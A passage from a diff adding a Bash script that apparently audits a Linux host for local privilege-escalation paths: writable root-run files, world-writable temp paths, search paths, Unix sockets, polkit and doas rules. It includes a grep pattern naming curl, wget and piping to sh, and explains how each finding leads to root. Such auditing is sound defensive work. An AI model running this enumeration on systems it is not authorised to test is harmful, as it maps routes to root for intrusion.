+            | awk "$ABS_AWK" | awk -F'\t' '{print $1 "\tc\tat job: " $2}'
+    } 2>/dev/null
+}
+
+SELF_PATH=$(readlink -f "$0" 2>/dev/null)
+SELF_NAME=$(basename "$0")
+RX_CRIT=""; RX_HIGH=""; RX_MED=""
+CUSTOM_ROOT_SCRIPTS=""; CRS_N=0
+RX_SEEN=" "
+HANDOVER=" "; HANDOVER_L=""
+SCANNED=" "
+SCAN_N=0
+
+rx_row() {   # BUCKET PATH REASON SOURCE
+    case "$RX_SEEN" in *" $2 "*) return ;; esac
+    RX_SEEN="${RX_SEEN}$2 "
+    local row="$2
+    why:  $3
+    used: $(printf '%s' "$4" | cut -c1-220)
+"
+    case "$1" in
+        CRIT) RX_CRIT="${RX_CRIT}${row}" ;;
+        HIGH) RX_HIGH="${RX_HIGH}${row}" ;;
+        *)    RX_MED="${RX_MED}${row}" ;;
+    esac
+}
+
+# Does LINE run or source PATH (as opposed to reading or writing it)?
+line_runs() {
+    local l="$1" p="$2"
+    l="${l#"${l%%[![:space:]]*}"}"
+    case "$l" in
+        "$p"*|*". $p"*|*"source $p"*|*"sh $p"*|*"bash $p"*|*"exec $p"*|*"python $p"*|*"python3 $p"*\
+        |*"perl $p"*|*"ruby $p"*|*"php $p"*|*"run-parts"*"$p"*|*"&& $p"*|*"; $p"*|*"| $p"*|*"\"$p\""*) return 0 ;;
+    esac
+    return 1
+}
+
+# A directory a root job uses may be locked while single files in it are not
+# (ACLs, a stray chmod). dir_children DIR LINE SOURCE
+dir_children() {
+    local d="$1" line="$2" src="$3" c n=0 sev
+    for c in "$d"/*; do
+        [ -e "$c" ] && [ ! -d "$c" ] && [ ! -S "$c" ] && [ -w "$c" ] || continue
+        sev=HIGH
+        case "$line" in *run-parts*|*' for '*|'for '*|*'. '*|*source*|*'*'*) is_execish "$c" && sev=CRIT ;; esac
+        rx_row "$sev" "$c" "file is writable by you, inside a directory this root job uses ($d)" "$src"
+        n=$((n + 1)); [ "$n" -ge 10 ] && break
+    done
+}
+
+# Root running a file that belongs to another account means that account
+# is one step from root. nonroot_owner FILE SOURCE KIND
+nonroot_owner() {
+    local f="$1" o
+    [ -O "$f" ] && return
+    o=$(stat -c '%U' "$f" 2>/dev/null) || return
+    case "$o" in root|"$ME"|UNKNOWN|'') return ;; esac
+    { [ "$3" = x ] || is_execish "$f"; } || return
+    rx_row MED "$f" "owned by '$o', not by root: whoever controls that account controls what root runs here" "$2"
+}
+
+# line_other_user LINE -> prints the account when the line starts its command
+# as someone other than root (su user -c, sudo -u, runuser, --chuid ...).
+line_other_user() {
+    local l u=""
+    case "$1" in *su*|*runuser*|*chuid*|*reuid*|*gosu*|*setuidgid*) ;; *) return 1 ;; esac
+    l=$(printf '%s' "$1" | sed -E "s/\"[^\"]*\"/ Q /g; s/'[^']*'/ Q /g")
+    u=$(printf '%s\n' "$l" | sed -nE 's/.*(sudo|runuser)[^|;&]*[[:space:]](-u|--user)[[:space:]=]*([A-Za-z0-9_.-]+).*/\3/p; s/.*--(chuid|reuid|user)[[:space:]=]+([A-Za-z0-9_.-]+).*/\2/p; s/.*(^|[[:space:];&|\/])(gosu|su-exec|setuidgid)[[:space:]]+([A-Za-z0-9_.-]+).*/\3/p' | head -1)
+    if [ -z "$u" ]; then
+        u=$(printf '%s\n' "$l" | sed -nE 's/.*(^|[[:space:];&|\/])(su|runuser)[[:space:]]+(.*)/\3/p' | head -1 \
+            | sed -E 's/[|;&].*//; s/(^|[[:space:]])-(c|s|g|G|w)[[:space:]]*[^[:space:]]+/ /g; s/(^|[[:space:]])--(command|shell)[[:space:]=]+[^[:space:]]+/ /g; s/(^|[[:space:]])-[A-Za-z-]*//g' \
+            | awk '{print $1}')
+    fi
+    case "$u" in ''|root|0|Q|'$'*) return 1 ;; esac
+    printf '%s' "$u"
+}
+
+# scan_script FILE SOURCE DEPTH — follow what a root-run script uses
+scan_script() {
+    local s="$1" src="$2" depth="$3" p line r sz stock=0 ou
+    [ "$SCAN_N" -lt 200 ] || return
+    case "$SCANNED" in *" $s "*) return ;; esac
+    [ "$s" = "$SELF_PATH" ] && return
+    [ -f "$s" ] && [ -r "$s" ] || return
+    case "$s" in /usr/bin/*|/usr/sbin/*|/bin/*|/sbin/*|/usr/lib/*|/lib/*|/usr/share/*|/usr/libexec/*) return ;; esac
+    sz=$(stat -c %s "$s" 2>/dev/null) || return
+    [ "$sz" -lt 262144 ] 2>/dev/null || return
+    grep -Iq . "$s" 2>/dev/null || return
+    SCANNED="${SCANNED}$s "; SCAN_N=$((SCAN_N + 1))
+    case "$s" in /etc/*) is_packaged "$s" && stock=1 ;; esac
+    if [ "$depth" -eq 1 ] && [ "$CRS_N" -lt 5 ]; then
+        case "$src$s" in "sudo rule"*|"doas rule"*|"configuration root reads"*|*/etc/profile*|*/etc/bash.bashrc|*/etc/zsh/*|*/root/.*) ;; *)
+            case "$s" in /etc/init.d/*|/etc/cron.daily/*|/etc/cron.weekly/*|/etc/cron.monthly/*|/etc/cron.hourly/*|/etc/profile*|/etc/bash.bashrc|/etc/update-motd.d/*|/etc/network/*|/etc/zsh/*|/etc/ppp/*|/etc/NetworkManager/*) crs_pk=1 ;; *) crs_pk=0 ;; esac
+            if [ "$crs_pk" -eq 0 ] || ! is_packaged "$s"; then
+                crs=$(grep -nE 'tar .*-[a-zA-Z]*x|unzip|curl |wget |\|[[:space:]]*(ba)?sh|eval |sudo -u|su -|runuser|chmod |chown |rsync |scp |mysql|/tmp/|/var/tmp/|/dev/shm|\*|sleep |\$\(|`|cp |mv |ln |git |docker |find .*-exec|xargs|php |python|perl ' "$s" 2>/dev/null \
+                    | grep -vE '^[0-9]+:[[:space:]]*#' | head -7 | cut -c1-150)
+                if [ -n "$crs" ]; then
+                    CRS_N=$((CRS_N + 1))
+                    CUSTOM_ROOT_SCRIPTS="${CUSTOM_ROOT_SCRIPTS}$s    (run via: $(printf '%s' "$src" | cut -c1-110))
+$(printf '%s\n' "$crs" | sed 's/^/  /')
+"
+                fi
+            fi ;;
+        esac
+    fi
+    while IFS=$'\t' read -r p line; do
+        [ -n "$p" ] || continue
+        case "$p" in
+            /dev/*|/proc/*|/sys/*|/usr/bin/*|/usr/sbin/*|/bin/*|/sbin/*|/usr/lib/*|/lib/*|/lib64/*|/usr/share/*|/usr/include/*) continue ;;
+            /dev|/proc|/sys|/tmp|/var/tmp|/dev/shm|/etc|/var|/usr|/home|/root|/opt|/srv|/run|/var/log|/var/run|/var/lib) continue ;;
+        esac
+        [ "$p" = "$s" ] && continue
+        case "$p" in *[-_.]) continue ;; esac
+        if [ -S "$p" ]; then
+            [ -w "$p" ] && SOCKS_EXTRA="${SOCKS_EXTRA}$p
+"
+            continue
+        fi
+        line=$(printf '%s' "$line" | sed 's/^[[:space:]]*//' | cut -c1-160)
+        # started as another account: not something root runs
+        if ou=$(line_other_user "$line"); then
+            [ "$ou" = "$ME" ] || [ ! -f "$p" ] || case "$HANDOVER" in *" $p "*) ;; *)
+                HANDOVER="${HANDOVER}$p "
+                HANDOVER_L="${HANDOVER_L}$p   (root starts it as $ou in $s)
+" ;; esac
+            continue
+        fi
+        # a distribution's own script: only what it runs matters, not every file it touches
+        if [ "$stock" -eq 1 ] && ! line_runs "$line" "$p"; then
+            case "$line" in rm\ *|*' rm '*|*mount*|*mkdir*|*touch*|*'[ -'*|*'test -'*|*'>'*|*chmod*|*chown*) continue ;; esac
+            [ -d "$p" ] && continue
+        fi
+        case "$p" in
+            /tmp/*|/var/tmp/*|/dev/shm/*)
+                # A fixed name in a world-writable directory: whoever creates it first owns it.
+                case "$p$line" in *XXXX*|*mktemp*|*tempfile*|*'$$'*) continue ;; esac
+                if [ ! -e "$p" ] || [ -w "$p" ] || [ -O "$p" ]; then
+                    if line_runs "$line" "$p"; then
+                        rx_row CRIT "$p" "fixed path in a world-writable directory, and root runs it" "$s ($src): $line"
+                    else
+                        rx_row MED "$p" "fixed path in a world-writable directory (symlink / pre-creation)" "$s ($src): $line"
+                    fi
+                fi
+                continue ;;
+        esac
+        if r=$(why_writable "$p"); then
+            if [ -d "$p" ]; then
+                case "$line" in
+                    *'*'*|*run-parts*|*' -R '*|*' -r '*|*--recursive*|*rsync*|*'tar '*|*chown*|*chmod*|*' for '*|'for '*)
+                        r="$r; this line works on everything in it (wildcard, loop or recursive operation)" ;;
+                esac
+                rx_row HIGH "$p/" "$r" "$s ($src): $line"
+            elif line_runs "$line" "$p" || is_execish "$p"; then
+                rx_row CRIT "$p" "$r" "$s ($src): $line"
+            else
+                rx_row HIGH "$p" "$r" "$s ($src): $line"
+            fi
+        elif [ -d "$p" ]; then
+            case "$line" in *PATH=*) continue ;; esac
+            dir_children "$p" "$line" "$s ($src): $line"
+        elif [ -f "$p" ]; then
+            nonroot_owner "$p" "$s ($src): $line" c
+            # follow only what is run or sourced; a file that is merely read is data
+            [ "$depth" -lt 3 ] && { line_runs "$line" "$p" || is_execish "$p"; } && scan_script "$p" "used by $s" $((depth + 1))
+        fi
+    done < <(awk "$ABS_AWK" "$s" 2>/dev/null | head -150)
+}
+
+if [ "$IS_ROOT" -eq 0 ]; then
+    L1=$( { l1_priority; l1_targets; } 2>/dev/null | awk -F'\t' '!seen[$1]++')
+    SOCKS_EXTRA=""
+    ALREADY=$(printf '%s\n%s\n%s\n' "$CRON_W" "$SVC_W" "$(printf '%s\n' "$CRON_DIRW" | awk '{print $1}')")
+    while IFS=$'\t' read -r p kind src; do
+        [ -n "$p" ] || continue
+        case "$p" in /dev/*|/proc/*|/sys/*|/dev|/proc|/sys|/|/tmp|/var/tmp) continue ;; esac
+        line_other_user "$src" >/dev/null && continue
+        # sockets are judged as sockets further down, not as files
+        if [ -S "$p" ]; then
+            [ -w "$p" ] && SOCKS_EXTRA="${SOCKS_EXTRA}$p
+"
+            continue
+        fi
+        if r=$(why_writable "$p"); then
+            printf '%s\n' "$ALREADY" | grep -qxF -- "$p" && continue
+            if [ -d "$p" ]; then
+                case "$src" in
+                    *'*'*|*' -R '*|*rsync*|*'tar '*|*chown*|*chmod*)
+                        r="$r; the job works on everything in it (wildcard or recursive operation)" ;;
+                esac
+                rx_row HIGH "$p/" "$r" "$src"
+            elif [ "$kind" = x ] || [ "$kind" = f ] || is_execish "$p"; then
+                # a whole directory of such files being replaceable is one finding, not twenty
+                case "$src$r" in
+                    "root runs every file in "*"can be replaced"*|"configuration root reads from "*"can be replaced"*)
+                        rx_row CRIT "${p%/*}/*" "${r%%, so *}, so every file in it can be replaced or added" "$src" ;;
+                    *)  rx_row CRIT "$p" "$r" "$src" ;;
+                esac
+            else
+                rx_row HIGH "$p" "$r" "$src"
+            fi
+        fi
+    done <<< "$L1"
+    # second pass, so that a file root runs directly is reported as such
+    # before it can turn up as a side effect of following another script
+    while IFS=$'\t' read -r p kind src; do
+        [ -n "$p" ] || continue
+        case "$p" in /dev/*|/proc/*|/sys/*|/dev|/proc|/sys|/|/tmp|/var/tmp) continue ;; esac
+        case "$RX_SEEN" in *" $p "*) continue ;; esac
+        line_other_user "$src" >/dev/null && continue
+        if [ -d "$p" ]; then
+            [ -w "$p" ] || dir_children "$p" "$src" "$src"
+        elif [ -f "$p" ] && [ ! -S "$p" ]; then
+            nonroot_owner "$p" "$src" "$kind"
+            [ "$kind" = f ] || scan_script "$p" "$src" 1
+        fi
+    done <<< "$L1"
+
+    if [ -n "$RX_CRIT" ]; then
+        add_finding CRIT "Files that root runs or loads, and that you can change" \
+            "$(printf '%s' "$RX_CRIT" | head -72)
+Takes effect the next time the job, service, login or command that uses the file runs." \
+            "$(printf '%s' "$RX_CRIT" | grep -v '^    ' | head -4 | sed 's/^/ls -ld /')"
+    fi
+    if [ -n "$RX_HIGH" ]; then
+        add_finding HIGH "Files and directories a root job works on, and that you can change" \
+            "$(printf '%s' "$RX_HIGH" | head -72)
+Read the job: a file it copies, chowns, archives or parses from here is input you control." \
+            "$(printf '%s' "$RX_HIGH" | grep -v '^    ' | head -4 | sed 's/^/ls -ld /')"
+    fi
+    if [ -n "$RX_MED" ]; then
+        add_finding MED "Root-run files owned by other accounts, and fixed /tmp paths used by root" \
+            "$(printf '%s' "$RX_MED" | head -45)" ""
+    fi
+
+    [ -n "$HANDOVER_L" ] && add_finding INFO "Programs root starts as another account (they run as that account, not as root)" \
+        "$(printf '%s' "$HANDOVER_L" | cap_list 6)" ""
+
+    # Drop-in directories of root units: a new *.conf there overrides the unit.
+    UNIT_DROPINS=""
+    # shellcheck disable=SC2086
+    while IFS= read -r d; do
+        [ -n "$d" ] || continue
+        r=$(why_writable "$d") && UNIT_DROPINS="${UNIT_DROPINS}$d  ($r)
+"
+    done < <(find $UNIT_DIRS -maxdepth 1 -type d \( -name '*.d' -o -name '*.wants' -o -name '*.requires' \) 2>/dev/null)
+    [ -n "$UNIT_DROPINS" ] && add_finding CRIT "Writable systemd drop-in directory" \
+        "$(printf '%s' "$UNIT_DROPINS" | cap_list 8)
+A .conf file placed here overrides settings of the unit it belongs to." \
+        "systemctl cat $(basename "$(printf '%s' "$UNIT_DROPINS" | head -1 | awk '{print $1}')" .d) 2>/dev/null"
+
+    # Directories whose contents root reads as configuration or runs.
+    CFG_DIRS_W=""
+    for d in /etc/apt/apt.conf.d /etc/logrotate.d /etc/pam.d /etc/polkit-1/rules.d /etc/polkit-1/localauthority \
+        /etc/dbus-1/system.d /etc/dbus-1/system-services /usr/share/dbus-1/system-services /etc/udev/rules.d \
+        /etc/ssh /etc/ssh/sshd_config.d /etc/update-motd.d /etc/NetworkManager/dispatcher.d /etc/network/if-up.d \
+        /etc/default /etc/security /etc/cron.weekly /etc/cron.monthly /etc/exports.d /etc/modprobe.d \
+        /etc/sysctl.d /etc/environment.d /etc/xinetd.d /etc/doas.d /etc/bash_completion.d /etc/rc.d \
+        /usr/local/bin /usr/local/sbin /usr/local/lib /usr/lib/systemd/system /usr/share/polkit-1/rules.d \
+        /usr/share/polkit-1/actions /etc/systemd /etc/systemd/user /etc/skel /root /root/.ssh; do
+        [ -d "$d" ] || continue
+        r=$(why_writable "$d") && CFG_DIRS_W="${CFG_DIRS_W}$d  ($r)
+"
+    done
+    [ -n "$CFG_DIRS_W" ] && add_finding HIGH "Writable directories that root reads configuration or programs from" \
+        "$(printf '%s' "$CFG_DIRS_W" | cap_list 12)
+Root picks up whatever is placed here: config drop-ins, hooks, or programs found through its PATH." \
+        "ls -ld $(printf '%s' "$CFG_DIRS_W" | head -3 | awk '{printf "%s ", $1}')"
+fi
+
+# ============ SEARCH PATHS ROOT INHERITS (PATH, PYTHONPATH, ...) ====
+# A directory you control in a search path used by root is a place to
+# answer a lookup first. Directories that do not exist yet count too.
+if [ "$IS_ROOT" -eq 0 ]; then
+    ENVP_BAD=""
+    ENVP_SEV=HIGH
+    while IFS=$'\t' read -r label var val; do
+        [ -n "$val" ] || continue
+        val=$(printf '%s' "$val" | tr -d '"'"'")
+        IFS=':' read -ra EPD <<< "$val"
+        for d in "${EPD[@]}"; do
+            case "$d" in *'$'*|*'%'*) continue ;; esac
+            case "$d" in
+                ""|.|./*|[!/]*)
+                    [ "$var" = PATH ] || [ "$var" = LD_LIBRARY_PATH ] || continue
+                    ENVP_BAD="${ENVP_BAD}$var in $label has a relative entry '${d:-<empty>}' (resolved from the job's working directory)
+" ; continue ;;
+            esac
+            if r=$(why_writable "$d"); then
+                ENVP_BAD="${ENVP_BAD}$var in $label: $d  ($r)
+"
+                case "$label" in *cron*|*systemd*|*sudo*|*"at job"*) ENVP_SEV=CRIT ;; esac
+            fi
+        done
+    done < <(
+        {
+            grep -HsE '^[[:space:]]*(export[[:space:]]+)?(PATH|PYTHONPATH|PERL5LIB|RUBYLIB|NODE_PATH|LD_LIBRARY_PATH|LD_PRELOAD|GEM_PATH|CLASSPATH)[[:space:]]*=' \
+                /etc/environment /etc/default/* /etc/sysconfig/* /etc/crontab /etc/cron.d/* /etc/profile /etc/profile.d/* \
+                /etc/bash.bashrc /etc/security/pam_env.conf /var/spool/cron/atjobs/* /var/spool/at/* 2>/dev/null \
+                | sed -E 's/^([^:]*):[[:space:]]*(export[[:space:]]+)?([A-Z0-9_]+)[[:space:]]*=[[:space:]]*/\1\t\3\t/' \
+                | sed -E 's#^/etc/(crontab|cron\.d/[^\t]*)\t#cron (/etc/\1)\t#; s#^/var/spool/[^\t]*\t#at job\t#'
+            # shellcheck disable=SC2086
+            grep -rHsoE '(PATH|PYTHONPATH|PERL5LIB|RUBYLIB|NODE_PATH|LD_LIBRARY_PATH|LD_PRELOAD)=[^" ]+' $UNIT_DIRS 2>/dev/null \
+                | grep -v ':Condition' \
+                | sed -E 's/^([^:]*):([A-Z0-9_]+)=/systemd unit \1\t\2\t/'
+            # EnvironmentFile targets of units
+            # shellcheck disable=SC2086
+            for ef in $(grep -rhsiE '^[[:space:]]*EnvironmentFile[[:space:]]*=' $UNIT_DIRS 2>/dev/null | cut -d= -f2- | sed 's/^[[:space:]]*-*//' | sort -u); do
+                [ -r "$ef" ] && grep -HsE '^[[:space:]]*(PATH|PYTHONPATH|PERL5LIB|RUBYLIB|NODE_PATH|LD_LIBRARY_PATH|LD_PRELOAD)=' "$ef" 2>/dev/null \
+                    | sed -E 's/^([^:]*):[[:space:]]*([A-Z0-9_]+)=/systemd EnvironmentFile \1\t\2\t/'
+            done
+            awk '/^ENV_(SU)?PATH/ {v=$2; sub(/^PATH=/, "", v); print "/etc/login.defs (" $1 ")\tPATH\t" v}' /etc/login.defs 2>/dev/null
+            sp=$( { printf '%s\n' "$SUDO_OUTPUT"; grep -hs secure_path /etc/sudoers /etc/sudoers.d/* 2>/dev/null; } \
+                | grep -oE 'secure_path="?[^", ]+' | head -1 | sed -E 's/secure_path="?//')
+            [ -n "$sp" ] && printf 'sudo secure_path\tPATH\t%s\n' "$sp"
+        } 2>/dev/null | sort -u
+    )
+    ENVP_BAD=$(printf '%s' "$ENVP_BAD" | grep -v '^$' | sort -u)
+    [ -n "$ENVP_BAD" ] && add_finding "$ENVP_SEV" "Search path used by root contains a directory you control" \
+        "$(printf '%s\n' "$ENVP_BAD" | cap_list 12)
+Commands, modules or libraries looked up through this variable are found in your directory first when it comes
+before the real location." \
+        "grep -rnE '(PATH|PYTHONPATH|PERL5LIB|LD_LIBRARY_PATH)=' /etc/environment /etc/default /etc/crontab /etc/cron.d /etc/systemd/system 2>/dev/null"
+
+    # Module search paths of the interpreters root scripts run under.
+    MODP_BAD=""
+    PY_DONE=""
+    for py in /usr/bin/python3 /usr/bin/python $(command -v python3 2>/dev/null); do
+        [ -x "$py" ] || continue
+        case " $PY_DONE " in *" $(readlink -f "$py") "*) continue ;; esac
+        PY_DONE="$PY_DONE $(readlink -f "$py")"
+        while IFS= read -r d; do
+            case "$d" in /*) ;; *) continue ;; esac
+            case "$d" in "$HOME"/*) continue ;; esac
+            r=$(why_writable "$d") && MODP_BAD="${MODP_BAD}$py sys.path: $d  ($r)
+"
+        done < <("$py" -I -c 'import sys; print("\n".join(sys.path))' 2>/dev/null)
+    done
+    if command -v perl >/dev/null 2>&1; then
+        while IFS= read -r d; do
+            case "$d" in /*) ;; *) continue ;; esac
+            r=$(why_writable "$d") && MODP_BAD="${MODP_BAD}perl @INC: $d  ($r)
+"
+        done < <(env -u PERL5LIB -u PERL5OPT perl -e 'print join("\n", @INC), "\n"' 2>/dev/null)
+    fi
+    [ -n "$MODP_BAD" ] && add_finding HIGH "Interpreter module directory you can write" \
+        "$(printf '%s' "$MODP_BAD" | grep -v '^$' | sort -u | cap_list 8)
+Every Python/Perl program started by root imports from these directories, so a module placed
+here is loaded by root-run scripts (cron jobs, sudo-allowed scripts, services)." \
+        "python3 -c 'import sys; print(sys.path)'"
+fi
+
+# ========================= UNIX SOCKETS ============================
+# A socket is an access-control boundary like a file. One you can write to
+# lets you talk to whatever listens on it, with that process's rights.
+if [ "$IS_ROOT" -eq 0 ]; then
+    SOCKS=$(timeout 25 find / /run /tmp /var/tmp /dev/shm -xdev -type s -writable ! -user "$ME" 2>/dev/null \
+        | grep -vE '^/run/(systemd|dbus|udev|user|uuidd|avahi-daemon|nscd|lvm|pcscd|chrony|irqbalance)/|^/run/(acpid\.socket|rpcbind\.sock|snapd\.socket|snapd-snap\.socket|sdp|cups/cups\.sock|minissdpd\.sock|NetworkManager/private[a-z-]*|wpa_supplicant/.*|gdm3?/.*|lightdm/.*|sendsigs\.omit\.d/.*|mcelog-client|dmeventd-(client|server)|rpc_pipefs/.*|initctl|irqbalance.*\.sock|multipathd?\.socket|iscsid\.socket|vmware/.*|ModemManager/.*|bluetooth/.*|pulse/.*)$|^/dev/log$|^/tmp/\.(X11|ICE|XIM|font)-unix/|^/snap/|^/proc/|^/(var/)?run/docker\.sock$|^/var/run/docker/docker\.sock$' \
+        | sort -u | head -40)
+    SOCKS=$( { printf '%s\n' "$SOCKS"; printf '%s' "$SOCKS_EXTRA"
+        for sk in /run/containerd/containerd.sock /run/crio/crio.sock /run/podman/podman.sock /var/lib/lxd/unix.socket \
+            /var/snap/lxd/common/lxd/unix.socket /run/libvirt/libvirt-sock /run/mysqld/mysqld.sock /var/lib/mysql/mysql.sock \
+            /run/redis/redis-server.sock /run/redis/redis.sock /run/postgresql/.s.PGSQL.5432 /run/php/*.sock \
+            /run/php-fpm/*.sock /run/uwsgi/*.sock /run/gunicorn.sock /run/supervisor.sock /var/run/supervisor.sock \
+            /run/buildkit/buildkitd.sock /var/lib/incus/unix.socket /run/incus/unix.socket; do
+            [ -S "$sk" ] && [ -w "$sk" ] && [ ! -O "$sk" ] && printf '%s\n' "$sk"
+        done; } | grep -v '^$' | grep -vE '^/(var/)?run/docker\.sock$|^/var/run/docker/docker\.sock$' | sort -u)
+    PS_ALL=$(ps -eo user=,args= 2>/dev/null | cut -c1-240)
+    while IFS= read -r sk; do
+        [ -n "$sk" ] || continue
+        sk_own=$(stat -c '%U' "$sk" 2>/dev/null)
+        sk_ls=$(ls -ld "$sk" 2>/dev/null)
+        sk_proc=$(printf '%s\n' "$PS_ALL" | grep -F -- "$sk" | grep -v 'gtfo-check' | head -2)
+        sk_cfg=$(timeout 5 grep -rlsF -- "$sk" /etc 2>/dev/null | head -3 | tr '\n' ' ')
+        sk_detail="$sk_ls${sk_proc:+
+process: $sk_proc}${sk_cfg:+
+named in: $sk_cfg}"
+        case "$sk" in
+            *docker*.sock*|*containerd*.sock*|*crio.sock|*cri-dockerd*|*podman.sock|*buildkit*.sock|*/lxd/unix.socket|*incus*/unix.socket|*libvirt-sock*|*dockershim.sock)
+                add_finding CRIT "Writable container/VM runtime socket: $sk" \
+                    "$sk_detail
+Whoever can talk to this socket can start containers or VMs as root, the same way as docker.sock." \
+                    "ls -l $sk
+id" ;;
+            *)
+                sk_kind=""
+                printf '%s\n%s\n' "$sk" "$sk_proc" | grep -qiE 'tmux|screen' && sk_kind=term
+                [ -z "$sk_kind" ] && printf '%s\n%s\n' "$sk" "$sk_proc" | grep -qiE 'mysql|maria|pgsql|postgres|redis|mongo|memcache' && sk_kind=db
+                [ -z "$sk_kind" ] && printf '%s\n%s\n' "$sk" "$sk_proc" | grep -qiE 'fpm|fastcgi|fcgi|uwsgi|gunicorn' && sk_kind=app
+                sk_root=0
+                [ "$sk_own" = root ] && sk_root=1
+                printf '%s\n' "$sk_proc" | grep -qE '^root ' && sk_root=1
+                case "$sk_kind" in
+                    term)
+                        if [ "$sk_root" -eq 1 ]; then
+                            add_finding CRIT "Root terminal session reachable through a socket you can write: $sk" \
+                                "$sk_detail
+A tmux/screen server socket: attaching gives the shell that runs inside it." \
+                                "ls -l $sk
+ps -eo user,args | grep -E '[t]mux|[s]creen'"
+                        else
+                            add_finding HIGH "Another user's tmux/screen socket is writable: $sk" "$sk_detail" "ls -l $sk"
+                        fi ;;
+                    db)
+                        sev=MED; [ "$sk_root" -eq 1 ] && printf '%s\n' "$sk_proc" | grep -qE '^root ' && sev=HIGH
+                        add_finding "$sev" "Database socket you can connect to: $sk" \
+                            "$sk_detail
+Local socket access often needs no password. A database server running as root can read
+and write files as root." \
+                            "ls -l $sk" ;;
+                    app)
+                        sev=HIGH
+                        grep -rqsE '^[[:space:]]*user[[:space:]]*=[[:space:]]*root' /etc/php/*/fpm/pool.d /etc/php-fpm.d 2>/dev/null && sev=CRIT
+                        add_finding "$sev" "Application server socket you can write: $sk" \
+                            "$sk_detail
+Requests sent straight to a FastCGI/WSGI socket run code as the pool's user, bypassing the web server." \
+                            "ls -l $sk
+grep -rnE '^(user|group|listen)' /etc/php/*/fpm/pool.d 2>/dev/null" ;;
+                    *)
+                        if [ "$sk_root" -eq 1 ]; then
+                            add_finding HIGH "Root-owned Unix socket you can write: $sk" \
+                                "$sk_detail
+Find the program that listens here and what it accepts: a root service on a socket open to you
+is an interface to root." \
+                                "ls -l $sk
+ps -eo user,pid,args | grep -F '$(basename "$sk")'"
+                        else
+                            add_finding MED "Unix socket of user $sk_own that you can write: $sk" "$sk_detail" "ls -l $sk"
+                        fi ;;
+                esac ;;
+        esac
+    done <<< "$(printf '%s\n' "$SOCKS" | grep -vE '^/(var/)?run/(minissdpd\.sock|NetworkManager/private[a-z-]*)$')"
+
+    # Abstract-namespace sockets have no file permissions at all.
+    ABS_SOCKS=$(awk '{print $NF}' /proc/net/unix 2>/dev/null | grep '^@' \
+        | grep -vE '^@/tmp/\.(X11|ICE)-unix|^@/tmp/dbus|^@/org/|^@ISCSIADM|^@userdb|^@[0-9a-f]{5,}$|^@/run/systemd|^@$' | sort -u | head -10)
+    [ -n "$ABS_SOCKS" ] && add_finding MED "Abstract-namespace Unix sockets (no permission checks)" \
+        "$(printf '%s\n' "$ABS_SOCKS" | cap_list 10)
+Any local user can connect to these. Check which process listens and what it does with input." \
+        "grep '@' /proc/net/unix"
+fi
+
+# ==================== POLKIT / DOAS / PAM / SSHD ===================
+# Ways to become root that are not sudo.
+in_my_groups() { printf ' %s ' "$MY_GROUPS" | grep -q " $1 "; }
+
+if [ "$IS_ROOT" -eq 0 ]; then
+    # --- polkit rules that say YES ---
+    while IFS= read -r pf; do
+        [ -n "$pf" ] && [ -r "$pf" ] || continue
+        case "$pf" in
+            *.rules) grep -q 'polkit\.Result\.YES' "$pf" 2>/dev/null || continue ;;
+            *)       grep -qiE '^Result(Any|Active|Inactive)[[:space:]]*=[[:space:]]*yes' "$pf" 2>/dev/null || continue ;;
+        esac
+        pk_mine=0
+        for g in $MY_GROUPS; do
+            grep -qE "isInGroup\([\"']$g[\"']\)|unix-group:$g([;[:space:]]|$)" "$pf" 2>/dev/null && pk_mine=1
+        done
+        grep -qE "subject\.user[[:space:]]*===?[[:space:]]*[\"']$ME[\"']|unix-user:($ME|\*)([;[:space:]]|$)" "$pf" 2>/dev/null && pk_mine=1
+        grep -qE 'isInGroup|subject\.user|unix-group:|unix-user:' "$pf" 2>/dev/null || pk_mine=1
+        is_packaged "$pf" && continue
+        pk_lines=$(grep -nE 'action\.id|isInGroup|subject\.(user|local|active)|Result\.(YES|AUTH)|^Identity|^Action|^Result' "$pf" 2>/dev/null | head -14)
+        if [ "$pk_mine" -eq 1 ]; then
+            pk_sev=HIGH
+            grep -qE 'policykit\.exec|systemd1\.manage-unit|packagekit|org\.freedesktop\.\*|Action=\*' "$pf" 2>/dev/null && pk_sev=CRIT
+            grep -q 'action\.id' "$pf" 2>/dev/null || pk_sev=CRIT
+            add_finding "$pk_sev" "polkit rule grants you an action without a password: $pf" \
+                "$pk_lines
+You match this rule (user $ME, groups: $MY_GROUPS). org.freedesktop.policykit.exec is pkexec:
+running any program as root. systemd1.manage-units is starting and stopping services." \
+                "cat $pf
+id
+pkaction 2>/dev/null | head -40"
+        else
+            add_finding MED "polkit rule grants a passwordless action to another user or group: $pf" \
+                "$pk_lines
+Not you, but it shows which account or group is one step from root." \
+                "cat $pf"
+        fi
+    done < <(find /etc/polkit-1 /usr/share/polkit-1/rules.d /var/lib/polkit-1 /usr/local/share/polkit-1 \
+        -type f \( -name '*.rules' -o -name '*.pkla' -o -name '*.conf' \) 2>/dev/null | head -80)
+
+    # --- doas ---
+    for dc in /etc/doas.conf /usr/local/etc/doas.conf /etc/doas.d/*.conf; do
+        [ -f "$dc" ] && [ -r "$dc" ] || continue
+        DOAS_OTHER=""
+        while IFS= read -r dl; do
+            [ -n "$dl" ] || continue
+            d_ident=$(printf '%s\n' "$dl" | sed -E 's/setenv[[:space:]]*\{[^}]*\}//' | awk '{for (i=2;i<=NF;i++) if ($i !~ /^(nopass|nolog|persist|keepenv|setenv)$/) {print $i; exit}}')
+            d_as=$(printf '%s\n' "$dl" | sed -nE 's/.*[[:space:]]as[[:space:]]+([^[:space:]]+).*/\1/p')
+            d_cmd=$(printf '%s\n' "$dl" | sed -nE 's/.*[[:space:]]cmd[[:space:]]+([^[:space:]]+).*/\1/p')
+            d_mine=0
+            case "$d_ident" in
+                :*) in_my_groups "${d_ident#:}" && d_mine=1 ;;
+                "$ME") d_mine=1 ;;
+            esac
+            if [ "$d_mine" -eq 0 ] || { [ -n "$d_as" ] && [ "$d_as" != root ]; }; then
+                DOAS_OTHER="${DOAS_OTHER}${dl}
+"
+                [ "$d_mine" -eq 0 ] && continue
+            fi
+            d_np=""; case " $dl " in *" nopass "*) d_np=" [nopass]" ;; esac
+            d_env=""; case " $dl " in *" keepenv "*|*" setenv "*) d_env="
+keepenv/setenv: your environment is passed to the command (PATH, PYTHONPATH, PERL5LIB, LD_* ...)" ;; esac
+            if [ -z "$d_cmd" ]; then
+                add_finding CRIT "doas: you may run any command as ${d_as:-root}$d_np" \
+                    "$dc: $dl$d_env" "doas -u ${d_as:-root} id"
+                continue
+            fi
+            d_b=$(basename "$d_cmd")
